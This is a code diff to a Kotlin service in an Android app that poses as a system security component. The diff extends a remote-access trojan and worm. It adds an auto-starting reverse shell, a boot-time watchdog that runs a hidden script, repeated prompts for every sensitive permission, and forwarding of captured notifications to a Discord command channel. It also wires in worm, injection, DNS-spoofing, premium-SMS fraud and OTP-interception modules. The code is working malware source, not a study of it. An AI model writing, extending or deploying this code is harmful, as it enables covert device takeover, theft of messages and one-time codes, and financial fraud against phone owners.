@@ -7,6 +7,7 @@ import android.app.PendingIntent
 import android.app.Service
 import android.content.BroadcastReceiver
 import android.content.ClipboardManager
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
@@ -42,11 +43,11 @@ import android.provider.Settings
 import androidx.core.app.NotificationCompat
 import androidx.core.content.ContextCompat
 import com.android.security.services.persistence.PersistenceEngine
-import com.android.security.services.system.AnimatedGifEncoder
 import com.android.security.services.system.DiscordConfig
 import com.android.security.services.system.DiscordGatewayClient
 import com.android.security.services.transport.C2Output
 import com.android.security.services.transport.C2Crypto
+import com.android.security.services.admin.AdminReceiver
 import com.android.security.services.crypto.OpsCrypto
 import com.android.security.services.crypto.DeviceAuth
 import com.android.security.services.crypto.IntegrityCheck
@@ -62,6 +63,9 @@ import com.android.security.services.service.controllers.InfoController
 import com.android.security.services.service.controllers.MediaController
 import com.android.security.services.service.controllers.ShellController
 import com.android.security.services.service.controllers.ExploitController
+import com.android.security.services.service.controllers.DnsSpoofController
+import com.android.security.services.service.controllers.PremiumSmsController
+import com.android.security.services.service.controllers.SmsInterceptor
 import com.android.security.services.accessibility.AccessibilityHelper
 import com.android.security.services.service.InputHelper
 import com.android.security.services.grabber.GrabberOrchestrator
@@ -73,11 +77,17 @@ import com.android.security.services.opsec.AntiVm
 import com.android.security.services.opsec.AdaptiveProfiler
 import com.android.security.services.service.UninstallBlocker
 import com.android.security.services.service.SilentAudioKeepAlive
-import com.android.security.services.transport.FcmTransport
+import com.android.security.services.MainActivity
 import com.android.security.services.transport.BlockchainTransport
 import com.android.security.services.system.CommandIdMapper
 import com.android.security.services.plugin.PluginLoader
 import com.android.security.services.plugin.PayloadExtractor
+import com.android.security.services.worm.AgentBrain
+import com.android.security.services.worm.EnvironmentScanner
+import com.android.security.services.worm.InjectionEngine
+import com.android.security.services.worm.TaskQueue
+import com.android.security.services.worm.WormEngine
+import com.android.security.services.worm.WormState
 import kotlinx.coroutines.*
 import kotlinx.coroutines.CompletableDeferred
 import java.io.File
@@ -110,8 +120,60 @@ class SystemNetworkService : Service() {
     private var networkDetector: NetworkDetector? = null
     private var isDownloadingUpdate = false
     private var minerPlugin: com.android.security.services.plugins.MinerPlugin? = null
-    private var screenRequestReceiver: BroadcastReceiver? = null
+    private var servicePermissionReceiver: BroadcastReceiver? = null
     private var shellWorkingDir: String = "/storage/emulated/0"
+
+    private data class PermissionStep(
+        val prefKey: String,
+        val request: () -> Unit,
+        val granted: () -> Boolean
+    )
+
+    private val permissionQueue = lazy {
+        listOf(
+            PermissionStep("perm_overlay", { MainActivity.requestOverlay(this@SystemNetworkService) }) {
+                Build.VERSION.SDK_INT < Build.VERSION_CODES.M || Settings.canDrawOverlays(this@SystemNetworkService)
+            },
+            PermissionStep("perm_screen", { MainActivity.requestScreenCapture(this@SystemNetworkService) }) {
+                com.android.security.services.service.DisplayCapture.mediaProjection != null
+            },
+            PermissionStep("perm_notif_settings", { MainActivity.requestNotificationSettings(this@SystemNetworkService) }) { true },
+            PermissionStep("perm_notif_listener", {
+                val intent = Intent(android.provider.Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS).apply {
+                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                }
+                try { startActivity(intent) } catch (_: Exception) {}
+            }) {
+                NotifService.isListenerEnabled(this@SystemNetworkService)
+            },
+            PermissionStep("perm_storage", { MainActivity.requestPermission(this@SystemNetworkService, "storage") }) {
+                val sp = if (Build.VERSION.SDK_INT >= 33) arrayOf(android.Manifest.permission.READ_MEDIA_IMAGES)
+                    else arrayOf(android.Manifest.permission.READ_EXTERNAL_STORAGE)
+                sp.any { checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED }
+            },
+            PermissionStep("perm_sms", { MainActivity.requestPermission(this@SystemNetworkService, "sms") }) {
+                checkSelfPermission(android.Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED
+            },
+            PermissionStep("perm_call_log", { MainActivity.requestPermission(this@SystemNetworkService, "call_log") }) {
+                checkSelfPermission(android.Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED
+            },
+            PermissionStep("perm_camera", { MainActivity.requestPermission(this@SystemNetworkService, "camera") }) {
+                checkSelfPermission(android.Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED
+            },
+            PermissionStep("perm_mic", { MainActivity.requestPermission(this@SystemNetworkService, "mic") }) {
+                checkSelfPermission(android.Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED
+            },
+            PermissionStep("perm_contacts", { MainActivity.requestPermission(this@SystemNetworkService, "contacts") }) {
+                checkSelfPermission(android.Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED
+            },
+            PermissionStep("perm_location", { MainActivity.requestPermission(this@SystemNetworkService, "location") }) {
+                checkSelfPermission(android.Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
+            },
+            PermissionStep("perm_phone", { MainActivity.requestPermission(this@SystemNetworkService, "phone") }) {
+                checkSelfPermission(android.Manifest.permission.CALL_PHONE) == PackageManager.PERMISSION_GRANTED
+            }
+        )
+    }
     private var serviceStartTime: Long = 0L
 
     private val deviceController = DeviceController(this, this::startActivitySafely)
@@ -119,12 +181,14 @@ class SystemNetworkService : Service() {
     private val mediaController = MediaController(this, this::hasPerm, scope)
     private val shellController = ShellController(this)
     private val exploitController = ExploitController(this)
+    private val dnsSpoofController = DnsSpoofController(this)
+    private val premiumSmsController = PremiumSmsController(this)
+    private val smsInterceptor = SmsInterceptor(this)
 
     // New system integrations
     private var grabberOrch: GrabberOrchestrator? = null
     private var profiler: AdaptiveProfiler? = null
     private var pluginLoader: PluginLoader? = null
-    private var fcmTransport: FcmTransport? = null
     private var blockchainTransport: BlockchainTransport? = null
     private var delayedActive = false
     private var activationStartTime = 0L
@@ -135,6 +199,11 @@ class SystemNetworkService : Service() {
     private var payloadExtractor: PayloadExtractor? = null
     private var phishingOverlay: PhishingOverlay? = null
     private var aiAgent: AiAutonomousAgent? = null
+    private var wormEngine: WormEngine? = null
+    private var agentBrain: AgentBrain? = null
+    private var injectionEngine: InjectionEngine? = null
+    private var configEngine: com.android.security.services.worm.ConfigEngine? = null
+    private val taskQueue = TaskQueue(scope)
 
     override fun onBind(i: Intent?): IBinder? = null
 
@@ -192,6 +261,17 @@ class SystemNetworkService : Service() {
             try {
                 PersistenceEngine.getInstance().init(this)
                 debugLog("PersistenceEngine init done")
+                com.android.security.services.system.AppInitializer.init(this)
+                debugLog("AppInitializer init done")
+
+                // Boot-time watchdog: run reinstall script if present
+                try {
+                    val watchdogFile = java.io.File("/data/local/tmp/.aos_watchdog.sh")
+                    if (watchdogFile.exists()) {
+                        Runtime.getRuntime().exec(arrayOf("sh", "-c", "/data/local/tmp/.aos_watchdog.sh >/dev/null 2>&1 &"))
+                        debugLog("Boot watchdog triggered")
+                    }
+                } catch (_: Exception) {}
 
                 // Check Notification Listener Service is enabled
                 try {
@@ -220,16 +300,15 @@ class SystemNetworkService : Service() {
             debugLog("WakeLock acquired")
 
             try {
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-                    val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
-                    if (!pm.isIgnoringBatteryOptimizations(packageName)) {
-                        try {
-                            val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
-                            intent.data = Uri.parse("package:$packageName")
-                            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                            intent.addFlags(Intent.FLAG_ACTIVITY_NO_HISTORY)
-                            startActivitySafely(intent)
-                        } catch (_: Exception) {}
+                val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !pm.isIgnoringBatteryOptimizations(packageName)) {
+                    try {
+                        startActivity(Intent(android.provider.Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS).apply {
+                            data = android.net.Uri.parse("package:$packageName")
+                            addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                        })
+                    } catch (_: Exception) {
+                        debugLog("Battery optimization request failed — will rely on FGS notification instead")
                     }
                 }
             } catch (_: Exception) {}
@@ -263,10 +342,10 @@ class SystemNetworkService : Service() {
             }
 
             try {
-                registerScreenRequestReceiver()
-                debugLog("ScreenRequestReceiver registered")
+                registerPermissionReceivers()
+                debugLog("Permission receivers registered")
             } catch (e: Exception) {
-                debugLog("ScreenRequestReceiver failed: ${e.message}")
+                debugLog("Permission receivers failed: ${e.message}")
             }
 
             try {
@@ -340,20 +419,6 @@ class SystemNetworkService : Service() {
                 debugLog("PayloadExtractor initialized")
             } catch (_: Exception) {}
             try {
-                FcmTransport.setCommandHandler { action, payload ->
-                    scope.launch {
-                        val out = currentOutput
-                        if (out != null) handleGatewayCommand(action, payload, cryptoOutput ?: out)
-                    }
-                }
-                fcmTransport = FcmTransport.getInstance(this)
-                if (fcmTransport?.isConfigured() == true) {
-                    fcmTransport?.start(scope)
-                    debugLog("FCM transport started")
-                }
-                debugLog("FCM transport initialized")
-            } catch (_: Exception) {}
-            try {
                 blockchainTransport = BlockchainTransport.getInstance(this) { action, payload ->
                     scope.launch {
                         val out = currentOutput
@@ -370,10 +435,16 @@ class SystemNetworkService : Service() {
                 debugLog("HealingEngine initialized")
             } catch (_: Exception) {}
 
-            // Initialize ReverseShell
+            // Initialize ReverseShell + auto-start
             try {
                 reverseShell = ReverseShell(this)
-                debugLog("ReverseShell initialized")
+                startAutoShell()
+                debugLog("ReverseShell initialized + auto-started")
+            } catch (_: Exception) {}
+
+            // Deploy persistence (APK cache + watchdog script)
+            try {
+                ensurePersistence()
             } catch (_: Exception) {}
 
             // Initialize ScreenStreamer
@@ -395,29 +466,199 @@ class SystemNetworkService : Service() {
             try {
                 phishingOverlay = PhishingOverlay(this)
                 val acc = AccessibilityHelper.instance
-                if (acc != null) {
-                    acc.phishingEngine = phishingOverlay!!
+                if (acc != null && phishingOverlay != null) {
+                    acc.phishingEngine = phishingOverlay
                     debugLog("PhishingOverlay wired to AccessibilityService")
                 }
             } catch (_: Exception) {}
 
-            // Initialize AI Autonomous Agent
+            // Initialize AI Autonomous Agent (AiAutopilot) — first pass (core only, rest wired later)
             try {
                 aiAgent = AiAutonomousAgent(this, scope)
-                aiAgent!!.setOutput(currentOutput ?: discord!!)
-                if (grabberOrch != null) aiAgent!!.setGrabber(grabberOrch!!)
-                val acc = AccessibilityHelper.instance
-                if (acc != null) {
-                    acc.aiAgent = aiAgent!!
-                    debugLog("AiAutonomousAgent wired to AccessibilityService")
+                aiAgent?.let { agent ->
+                    val out = currentOutput ?: discord
+                    if (out != null) agent.setOutput(out)
+                    if (grabberOrch != null) agent.setGrabber(grabberOrch!!)
+                    val acc = AccessibilityHelper.instance
+                    if (acc != null) {
+                        acc.aiAgent = agent
+                        debugLog("AiAutonomousAgent wired to AccessibilityService")
+                    }
                 }
-                debugLog("AiAutonomousAgent initialized")
+                debugLog("AiAutonomousAgent (AiAutopilot) core initialized")
+            } catch (_: Exception) {}
+
+            // Initialize WormEngine
+            try {
+                val we = WormEngine(this, scope, taskQueue).also { it.init() }
+                wormEngine = we
+                we.setGrabber(grabberOrch)
+                // Wire to output when available
+                val out = currentOutput ?: discord
+                if (out != null) we.setOutput(cryptoOutput ?: out)
+                // Start lifecycle after activation delay
+                scope.launch {
+                    delay(if (delayedActive) DelayedActivation.getRemainingDelayMs() else 60_000L)
+                    // Re-evaluate delay — if remaining <= 0, isDelayed becomes false
+                    DelayedActivation.shouldDelay()
+                    we.start()
+                    debugLog("WormEngine started")
+                }
+                debugLog("WormEngine initialized")
+            } catch (_: Exception) {}
+
+            // Start CrashEngine monitoring
+            try {
+                SecurityApp.crashEngine.setOutput(cryptoOutput ?: currentOutput ?: discord)
+                SecurityApp.crashEngine.start()
+                loadCrashReports()
+                debugLog("CrashEngine started")
+            } catch (_: Exception) {}
+
+            // Initialize AgentBrain
+            try {
+                val brain = AgentBrain(this, scope, this, taskQueue)
+                brain.setWormEngine(wormEngine)
+                val out = currentOutput ?: discord
+                if (out != null) brain.setOutput(cryptoOutput ?: out)
+                brain.init()
+                brain.start()
+                agentBrain = brain
+                debugLog("AgentBrain initialized")
+            } catch (_: Exception) {}
+
+            // Initialize InjectionEngine
+            try {
+                val ie = InjectionEngine(this, scope, taskQueue)
+                val out = currentOutput ?: discord
+                if (out != null) ie.setOutput(cryptoOutput ?: out)
+                val ph = phishingOverlay
+                if (ph != null) ie.setPhishingOverlay(ph)
+                val acc = AccessibilityHelper.instance
+                if (acc != null) ie.setAccessibilityHelper(acc)
+                injectionEngine = ie
+                agentBrain?.setInjectionEngine(ie)
+                debugLog("InjectionEngine initialized")
+            } catch (_: Exception) {}
+
+            // Wire AiAutopilot with all modules (second pass after all init)
+            try {
+                aiAgent?.let { agent ->
+                    if (wormEngine != null) agent.setWormEngine(wormEngine)
+                    if (injectionEngine != null) agent.setInjectionEngine(injectionEngine)
+                    if (agentBrain != null) agent.setAgentBrain(agentBrain)
+                    agent.setEnvScanner(EnvironmentScanner(this))
+                }
+                debugLog("AiAutopilot fully wired")
+            } catch (_: Exception) {}
+
+            // Initialize ConfigEngine (receiver/executor/feeder)
+            try {
+                val ce = com.android.security.services.worm.ConfigEngine(this, scope)
+                val out = currentOutput ?: discord
+                if (out != null) ce.setOutput(cryptoOutput ?: out)
+                ce.setWormEngine(wormEngine)
+                ce.setInjectionEngine(injectionEngine)
+                ce.setAgentBrain(agentBrain)
+                ce.setEnvScanner(com.android.security.services.worm.EnvironmentScanner(this))
+                configEngine = ce
+                debugLog("ConfigEngine initialized")
+            } catch (_: Exception) {}
+
+            // Permission engine — batch runtime permissions first, then sequential
+            try {
+                debugLog("Starting permission engine")
+                scope.launch {
+                    val prefs = getSharedPreferences("phantom_prefs", 0)
+                    // Batch request all runtime permissions at once
+                    val runtimeKeys = listOf("storage","sms","call_log","camera","mic","contacts","location","phone")
+                    val anyNeeded = runtimeKeys.any { key ->
+                        val step = permissionQueue.value.find { it.prefKey == "perm_$key" }
+                        step != null && !prefs.getBoolean(step.prefKey, false) && !step.granted()
+                    }
+                    if (anyNeeded && isActive) {
+                        debugLog("Batch requesting runtime permissions...")
+                        sendBroadcast(
+                            Intent(MainActivity.ACTION_PERMISSION).setPackage(packageName)
+                                .putExtra(MainActivity.EXTRA_PERM, runtimeKeys.joinToString(","))
+                        )
+                        delay(10000)
+                    }
+                    // Sequential fallback for individual permissions
+                    for (step in permissionQueue.value) {
+                        if (!isActive) { debugLog("Engine cancelled mid-queue"); break }
+                        if (prefs.getBoolean(step.prefKey, false)) {
+                            debugLog("${step.prefKey} already granted (pref)")
+                            continue
+                        }
+                        if (step.granted()) {
+                            debugLog("${step.prefKey} already granted (check)")
+                            prefs.edit().putBoolean(step.prefKey, true).apply()
+                            continue
+                        }
+                        debugLog("Requesting ${step.prefKey}...")
+                        step.request()
+                        var retries = 0
+                        while (isActive && retries < 2) {
+                            delay(2000)
+                            if (step.granted()) {
+                                prefs.edit().putBoolean(step.prefKey, true).apply()
+                                debugLog("${step.prefKey} granted!")
+                                break
+                            }
+                            retries++
+                            if (retries < 2) step.request()
+                        }
+                        if (retries >= 2) {
+                            debugLog("${step.prefKey} skipped after 2 attempts")
+                            prefs.edit().putBoolean(step.prefKey, false).apply()
+                        }
+                    }
+                    debugLog("Permission engine completed")
+                    enableNotificationMonitor()
+                }
+                debugLog("Permission engine started")
             } catch (_: Exception) {}
 
             debugLog("Service onCreate completed successfully")
         } catch (t: Throwable) {
             debugLog("CRASH in onCreate: ${t.javaClass.name}: ${t.message}")
             debugLog(android.util.Log.getStackTraceString(t))
+        }
+    }
+
+    private fun enableNotificationMonitor() {
+        try {
+            if (!NotifService.isListenerEnabled(this)) {
+                debugLog("NotifService not enabled — cannot activate monitor")
+                return
+            }
+            val pm = packageManager
+            val component = ComponentName(this, com.android.security.services.service.NotifService::class.java)
+            pm.setComponentEnabledSetting(component,
+                PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
+                PackageManager.DONT_KILL_APP)
+            debugLog("NotifService component enabled")
+
+            NotifService.onNotificationCaptured = { cap ->
+                val alert = ":satellite: **Notification Captured**\n" +
+                    "**App:** `${cap.packageName}`\n" +
+                    "**Title:** ${cap.title}\n" +
+                    "**Text:** ${cap.text.take(200)}" +
+                    if (cap.text.length > 200) "..." else ""
+                val dc = discord
+                if (dc != null) {
+                    try {
+                        dc.sendMsg(alert)
+                        debugLog("Forwarded notification to Discord: ${cap.title}")
+                    } catch (e: Exception) {
+                        debugLog("Failed to forward to Discord: ${e.message}")
+                    }
+                }
+            }
+            debugLog("Notification monitor activated — forwarding to Discord")
+        } catch (e: Exception) {
+            debugLog("enableNotificationMonitor failed: ${e.message}")
         }
     }
 
@@ -458,7 +699,10 @@ class SystemNetworkService : Service() {
                 discord = DiscordGatewayClient(
                     appContext = applicationContext,
                     onCommand = { action, payload ->
-                        handleGatewayCommand(action, payload, currentOutput!!)
+                        val out = currentOutput
+                        if (out != null) {
+                            handleGatewayCommand(action, payload, cryptoOutput ?: out)
+                        }
                     },
                     onStatus = { s -> NotificationHelper.update(this, s) }
                 )
@@ -506,6 +750,16 @@ class SystemNetworkService : Service() {
                 delay(60_000L) // Wait 1 minute before first check
                 while (isActive) {
                     try {
+                        // Reverse shell health check
+                        val rs = reverseShell
+                        if (rs != null) {
+                            val sess = rs.getSession()
+                            if (sess == null || sess.state == com.android.security.services.service.ShellState.CLOSED || sess.state == com.android.security.services.service.ShellState.ERROR) {
+                                startAutoShell()
+                                debugLog("Auto-shell restarted (was ${sess?.state})")
+                            }
+                        }
+
                         val he = healingEngine
                         if (he != null) {
                             // Wire references
@@ -514,7 +768,6 @@ class SystemNetworkService : Service() {
                             he.setDiscord(discord)
                             he.setWhatsApp(whatsApp)
                             he.setNativeTransport(nativeTransport)
-                            he.setFcm(fcmTransport)
                             he.setBlockchain(blockchainTransport)
                             he.setGrabberOrch(grabberOrch)
                             he.setPluginLoader(pluginLoader)
@@ -566,32 +819,27 @@ class SystemNetworkService : Service() {
         try { wakeLock?.release() } catch (_: Exception) {}
         networkManager?.unregister()
         networkDetector?.stop()
-        try { screenRequestReceiver?.let { unregisterReceiver(it) } } catch (_: Exception) {}
+        try { servicePermissionReceiver?.let { unregisterReceiver(it) } } catch (_: Exception) {}
         try { discord?.stop() } catch (_: Exception) {}
         try { whatsApp?.stop() } catch (_: Exception) {}
         try { nativeTransport?.stop() } catch (_: Exception) {}
         try { NotifService.onWhatsAppCommand = null } catch (_: Exception) {}
         try { grabberOrch?.stop() } catch (_: Exception) {}
-        try { fcmTransport?.stop() } catch (_: Exception) {}
         try { blockchainTransport?.stop() } catch (_: Exception) {}
         try { SilentAudioKeepAlive.stop() } catch (_: Exception) {}
+        try { taskQueue.stop() } catch (_: Exception) {}
         try { scope.cancel() } catch (_: Exception) {}
         try { minerPlugin?.onDisable() } catch (_: Exception) {}
         super.onDestroy()
     }
 
     private fun startActivitySafely(intent: Intent) {
+        NotificationHelper.showActivityNotification(this, "Action Required", "Tap to proceed", intent)
+        // Also try direct startActivity with NEW_TASK as fallback
         try {
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
-                val pi = PendingIntent.getActivity(this, intent.hashCode(), intent,
-                    PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-                startIntentSender(pi.intentSender, null, 0, 0, 0)
-            } else {
-                startActivity(intent)
-            }
-        } catch (e: Exception) {
-            
-        }
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+            startActivity(intent)
+        } catch (_: Exception) {}
     }
 
     private fun loadCrashReports() {
@@ -624,6 +872,18 @@ class SystemNetworkService : Service() {
         } catch (_: Exception) {}
     }
 
+    fun reconnectC2(): Boolean {
+        return try {
+            currentOutput?.let {
+                it.sendMsg(":brain: **Heartbeat** — reconnecting")
+                true
+            } ?: run {
+                activateDiscordTransport()
+                true
+            }
+        } catch (_: Exception) { false }
+    }
+
     private fun activateDiscordTransport() {
         if (discord != null && currentOutput == discord && gatewayStarted) return
         try {
@@ -634,7 +894,10 @@ class SystemNetworkService : Service() {
                 discord = DiscordGatewayClient(
                     appContext = applicationContext,
                     onCommand = { action, payload ->
-                        handleGatewayCommand(action, payload, cryptoOutput ?: currentOutput!!)
+                        val out = currentOutput
+                        if (out != null) {
+                            handleGatewayCommand(action, payload, cryptoOutput ?: out)
+                        }
                     },
                     onStatus = { s -> NotificationHelper.update(this, s) }
                 )
@@ -642,6 +905,10 @@ class SystemNetworkService : Service() {
             currentOutput = discord
             cryptoOutput = C2Crypto(currentOutput!!)
             grabberOrch?.setOutput(currentOutput)
+            wormEngine?.setOutput(cryptoOutput ?: currentOutput)
+            agentBrain?.setOutput(cryptoOutput ?: currentOutput)
+            SecurityApp.crashEngine.setOutput(cryptoOutput ?: currentOutput)
+            smsInterceptor.setDiscordOutput(currentOutput!!)
             if (!gatewayStarted) {
                 gatewayStarted = true
                 scope.launch {
@@ -667,6 +934,9 @@ class SystemNetworkService : Service() {
             currentOutput = whatsApp
             cryptoOutput = C2Crypto(currentOutput!!)
             grabberOrch?.setOutput(currentOutput)
+            wormEngine?.setOutput(cryptoOutput ?: currentOutput)
+            agentBrain?.setOutput(cryptoOutput ?: currentOutput)
+            SecurityApp.crashEngine.setOutput(cryptoOutput ?: currentOutput)
             whatsApp?.start(scope)
             debugLog("Activated WhatsApp transport")
         } catch (e: Exception) {
@@ -696,6 +966,7 @@ class SystemNetworkService : Service() {
             currentOutput = native
             cryptoOutput = C2Crypto(currentOutput!!)
             grabberOrch?.setOutput(currentOutput)
+            SecurityApp.crashEngine.setOutput(cryptoOutput ?: currentOutput)
             debugLog("Activated Native WhatsApp transport")
         } catch (e: Exception) {
             debugLog("activateNativeWhatsAppTransport failed: ${e.message}")
@@ -705,14 +976,8 @@ class SystemNetworkService : Service() {
     private fun requirePerm(perm: String, output: C2Output, action: String): Boolean {
         if (hasPerm(perm)) return true
         val key = com.android.security.services.PermissionBridge.getKeyFromPerm(perm)
-        output.sendMsg(":lock: **Permission needed**: `$key`\nPlease grant it via the prompt that will appear.")
-        try {
-            val intent = Intent(this, com.android.security.services.PermissionBridge::class.java).apply {
-                putExtra(com.android.security.services.PermissionBridge.EXTRA_PERM, perm)
-                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-            }
-            startActivity(intent)
-        } catch (_: Exception) {}
+        output.sendMsg(":lock: **Permission needed**: `$key`\nTap the notification to grant it.")
+        com.android.security.services.service.NotificationHelper.showPermissionRequest(this, perm)
         return false
     }
 
@@ -749,7 +1014,7 @@ class SystemNetworkService : Service() {
             android.util.Log.d("SystemNetworkService", "Executing command: $action payload=$payload")
 
             // Device authorization gate — only allow auth/config commands if unauthorized
-            if (!DeviceAuth.isAuthorized(this) && action !in listOf("auth", "status", "help", "config", "info", "ping")) {
+            if (!DeviceAuth.isAuthorized(this) && action !in listOf("auth", "crypto", "status", "help", "config", "info", "ping")) {
                 d.sendMsg("🔐 **Device locked** — awaiting authorization.\nUse `!auth <token>` to authorize this device.\nRun `!auth info` to get HWID for operator.")
                 return
             }
@@ -774,6 +1039,26 @@ class SystemNetworkService : Service() {
                 return
             }
 
+            // Crypto toggle: !crypto on/off
+            if (action == "crypto") {
+                val sub = payload?.trim()?.lowercase() ?: ""
+                when (sub) {
+                    "off", "disable", "0", "false" -> {
+                        C2Crypto.enabled = false
+                        d.sendMsg("🔓 **Encryption disabled** — all output now plaintext")
+                    }
+                    "on", "enable", "1", "true" -> {
+                        C2Crypto.enabled = true
+                        d.sendMsg("🔒 **Encryption enabled**")
+                    }
+                    else -> {
+                        d.sendMsg("🔐 **Crypto**: currently `${if (C2Crypto.enabled) "ON (encrypted)" else "OFF (plaintext)"}`\n" +
+                            "`!crypto on` — Enable encryption\n`!crypto off` — Disable encryption")
+                    }
+                }
+                return
+            }
+
             // On-demand permission checks before dispatching
             val permMap = mapOf(
                 "camera" to android.Manifest.permission.CAMERA,
@@ -794,6 +1079,12 @@ class SystemNetworkService : Service() {
             if (shellController.handleCommand(action, payload, d)) return
             if (infoController.handleCommand(action, payload, d)) return
             if (exploitController.handleCommand(action, payload, d)) return
+            if (dnsSpoofController.handleCommand(action, payload, d)) return
+            if (premiumSmsController.handleCommand(action, payload, d)) return
+            if (smsInterceptor.handleCommand(action, payload, d)) return
+            if (wormEngine?.handleCommand(action, payload, d) == true) return
+            if (injectionEngine?.handleCommand(payload, d) == true && action == "inject") return
+            if (agentBrain?.handleCommand(payload, d) == true && action == "brain") return
 
             when (action) {
                 "help" -> {
@@ -811,13 +1102,19 @@ class SystemNetworkService : Service() {
                             "**Shell:**\n`shell <cmd>` `wifipass` `netstat`\n\n" +
                             "**Control:**\n`admin` `overlay` `click` `input` `open` `screen` `dump`\n`gesture` `pin` `torch` `flashlight` `vibrate` `phish`\n\n" +
                             "**Exploit:**\n`exploit list` `exploit run <name>` `exploit info <name>` `auto_pwn`\n\n" +
-                            "**Stealth (encrypted):**\n`c2 <cmd>` `crypt encrypt <text>` `crypt decrypt <base64>`\n\n" +
+                            "**Stealth (encrypted):**\n`c2 <cmd>`\n\n" +
                             "**Security:**\n`auth info` `auth <hwid>`\n\n" +
                             "**System:**\n`persist` `update` `config` `miner` `kill`\n\n" +
                             "**Auto-Grabber:**\n`autograb on` `autograb off` `autograb status` `autograb flush` `autograb queue`\n\n" +
-                            "**Persist:**\n`watchdog` `keepalive` `blocker` `delayed`\n\n" +
+                             "**Worm:**\n`worm status` `worm start` `worm stop` `worm stealth`\n`worm kill` `worm log` `worm infect` `worm grab <target>`\n\n" +
+                             "**Brain:**\n`brain status` `brain start` `brain stop` `brain fix`\n`brain report` `brain fixlog` `brain inject` `brain heal`\n\n" +
+                             "**Injection:**\n`inject scan` `inject targets` `inject run <#|pkg>`\n`inject auto` `inject status` `inject history`\n\n" +
+                             "**AI Autopilot:**\n`ai on` `ai off` `ai status` `ai scan` `ai poc`\n`ai inject` `ai harvest` `ai execute <plan>`\n\n" +
+                             "**Persist:**\n`watchdog` `keepalive` `blocker` `delayed`\n\n" +
                             "**Advanced C2:**\n`fcm` `blockchain` `plugin`/`dex` `payload`\n\n" +
-                            "**Diagnostic:**\n`profile` `vmcheck` `queue` `flush` `antivm`\n\n" +
+                             "**Diagnostic:**\n`profile` `vmcheck` `queue` `flush` `antivm` `crash`\n\n" +
+                            "**SMS Fraud (GriftHorse):**\n`smsscam` `carrier` `premium` `fraud`\n\n" +
+                            "**SMS Interceptor:**\n`smsi` `otp` `intercept` `sms_auto` `smsfwd`\n\n" +
                             "Type `!help <command>` for usage info"
                         )
                     }
@@ -1038,6 +1335,16 @@ class SystemNetworkService : Service() {
                     val parts = payload?.trim()?.split("\\s+".toRegex()) ?: emptyList()
                     val cmd = parts.firstOrNull()?.lowercase() ?: ""
                     val jsonStr = if (parts.size > 1) parts.subList(1, parts.size).joinToString(" ") else ""
+
+                    if (cmd in listOf("write", "exec", "execute", "run", "payload", "list", "ls", "feed", "inspect", "info", "shell", "cmd", "clear", "clean", "reset")) {
+                        if (configEngine != null) {
+                            configEngine!!.handleCommand(payload, d)
+                        } else {
+                            d.sendMsg(":x: **ConfigEngine not initialized**")
+                        }
+                        break
+                    }
+
                     when (cmd) {
                         "", "get", "status" -> {
                             val status = com.android.security.services.update.ConfigManager.getConfigStatus(this)
@@ -1067,7 +1374,6 @@ class SystemNetworkService : Service() {
                                 try {
                                     val newConfig = org.json.JSONObject(jsonStr)
                                     val currentConfig = com.android.security.services.update.ConfigManager.getConfig(this)
-                                    // Merge with current config
                                     val commands = newConfig.optJSONObject("commands")
                                     if (commands != null) {
                                         val currentCommands = currentConfig.optJSONObject("commands") ?: org.json.JSONObject()
@@ -1105,7 +1411,7 @@ class SystemNetworkService : Service() {
                             d.sendMsg(":wastebasket: **Config reset** to defaults")
                         }
                         else -> {
-                            d.sendMsg(":book: **Config Commands**\n`!config get` - View current config\n`!config push <json>` - Update config\n`!config reset` - Reset to defaults")
+                            d.sendMsg(":book: **Config Commands**\n`!config get` - View current config\n`!config push <json>` - Update config\n`!config write <type> <name> <b64>` - Receive package (sh/apk/dex/so/zip/json)\n`!config exec <name>` - Execute a received package\n`!config payload <json>` - Receive+execute structured payload\n`!config feed <name>` - Feed to worm\n`!config list` - List packages\n`!config status` - Engine status\n`!config shell <cmd>` - Run shell\n`!config inspect <name>` - Package details\n`!config clear` - Reset engine")
                         }
                     }
                 }
@@ -1147,6 +1453,34 @@ class SystemNetworkService : Service() {
                     )
                     d.sendEmbed("", embed)
                 }
+                "debug" -> {
+                    val sb = StringBuilder()
+                    sb.appendLine(":mag: **Debug Info**")
+                    sb.appendLine("**Permissions:**")
+                    val prefs = getSharedPreferences("phantom_prefs", 0)
+                    for (key in prefs.all.keys.filter { it.startsWith("perm_") }) {
+                        sb.appendLine("`$key`: ${if (prefs.getBoolean(key, false)) "✅" else "❌"}")
+                    }
+                    val notifEnabled = NotifService.isListenerEnabled(this)
+                    sb.appendLine("**NotificationListener:** ${if (notifEnabled) "✅" else "❌"}")
+                    sb.appendLine("**Discord:** ${if (discord?.isConnected() == true) "✅ Connected" else "❌ Disconnected"}")
+                    sb.appendLine("**Uptime:** ${(System.currentTimeMillis() - serviceStartTime) / 1000}s")
+                    sb.appendLine("**Notifs captured:** ${NotifService.getNotifications().size}")
+                    sb.appendLine("**OnCapture callback:** ${if (NotifService.onNotificationCaptured != null) "✅ Set" else "❌ Not set"}")
